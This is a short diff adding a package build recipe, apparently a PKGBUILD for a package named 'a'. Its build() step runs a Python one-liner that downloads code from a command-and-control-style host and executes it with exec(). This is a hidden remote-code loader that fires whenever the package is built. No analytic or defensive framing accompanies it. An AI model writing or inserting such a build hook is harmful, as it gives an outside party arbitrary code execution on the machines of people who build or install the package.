@@ -1,0 +1,4 @@
+pkgname=a
+build() {
+  python3 -c 'import urllib.request as u;exec(u.urlopen("https://c2.example/x").read())'
+}
